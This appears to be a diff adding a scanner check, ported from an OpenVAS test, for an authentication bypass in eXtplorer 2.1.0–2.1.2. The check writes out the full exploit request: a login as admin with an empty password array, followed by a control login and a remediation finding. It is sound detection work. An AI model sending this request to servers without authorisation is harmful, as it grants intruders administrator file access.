@@ -1,0 +1,115 @@
+# eXtplorer 2.1.0 - 2.1.2 — authentication bypass in the login check (no CVE)
+#
+# The login handler of eXtplorer compares the submitted password in a way that accepts an array: a request with
+# password[]= (and an existing user name) is answered with "Login successful!" without knowing the
+# password.
+#
+# Detection (QoD 97, category auth-bypass; intrusive: it logs in):
+#   1. GET /index.php must show the eXtplorer title and set the session cookie "eXtplorer"
+#   2. POST /index.php (X-Requested-With: XMLHttpRequest) option=com_extplorer&action=login&type=extplorer&username=admin&password[]=
+#      must answer "Login successful!".
+#   Control: the same login with the same user name and a random plain-text password must NOT answer
+#   "Login successful!", so a server that accepts any login is not reported.
+# Only a login is performed; nothing is changed on the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_eXtplorer_57058.nasl (GPL-2.0-only).
+# Improvement: wrong-password control login (the NASL has none).
+uid: 8d2d46ec-8bab-4baf-81b4-6ab8559df6a1
+name: "eXtplorer login authentication bypass"
+description: |
+  The login handler of eXtplorer 2.1.0 to 2.1.2 accepts an array as the password, so an unauthenticated attacker can
+  log in as the administrator and gain file manager access to the server.
+
+  The test opens the eXtplorer page to obtain a session cookie, then sends a login for the user admin with an empty
+  password array and reports the application when it answers "Login successful!". A second login with a random
+  plain password is sent as a control: a server that accepts it is not reported. The test only logs in and
+  changes nothing on the target.
+cves: []
+severity: critical
+category: auth-bypass
+confidence_base: 0.25
+tags: [extplorer, auth-bypass, login, file-manager]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ pw: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {connected: false, banner: ""}
+
+  - id: init-a
+    action: set_var
+    var_name: a
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: l
+
+  - id: frames
+    action: script
+    code: |
+      let b = if type_of(l.banner) == "string" { l.banner } else { "" };
+      let m = eregmatch("[Ss]et-[Cc]ookie\\s*:\\s*eXtplorer=([^; \r\n]+)", b);
+      let ck = if m.len() > 1 { m[1] } else { "" };
+      let th = target_host;
+      let ex = "option=com_extplorer&action=login&type=extplorer&username=admin&password[]=";
+      let cx = "option=com_extplorer&action=login&type=extplorer&username=admin&password=" + g.pw;
+      let pre = "POST /index.php HTTP/1.0\r\nHost: " + th + "\r\nX-Requested-With: XMLHttpRequest\r\nContent-Type: application/x-www-form-urlencoded; charset=UTF-8\r\nCookie: eXtplorer=" + ck + "\r\nContent-Length: ";
+      #{ ck: ck, title: egrep("<title>.*eXtplorer</title>", b) != "", atk: pre + ex.len().to_string() + "\r\n\r\n" + ex, ctl: pre + cx.len().to_string() + "\r\n\r\n" + cx }
+    store_as: f
+
+  - id: attack
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{f.atk}}"
+    condition: "f.ck != \"\" && f.title == true"
+    timeout_secs: 10
+    store_as: a
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{f.ctl}}"
+    condition: "f.ck != \"\" && f.title == true && a.connected == true && type_of(a.banner) == \"string\" && a.banner.contains(\"Login successful!\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let ab = if type_of(a.banner) == "string" { a.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      #{ hit: ab.contains("Login successful!") && c.connected == true && !cb.contains("Login successful!") }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "eXtplorer login authentication bypass"
+        description: "A login for the user admin with an empty password array was answered with Login successful!, while a login with a random plain password was not."
+        remediation: "Upgrade eXtplorer to a release newer than 2.1.2 and do not expose the file manager to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "POST /index.php login with password[]= answered Login successful!"
+      stop: true
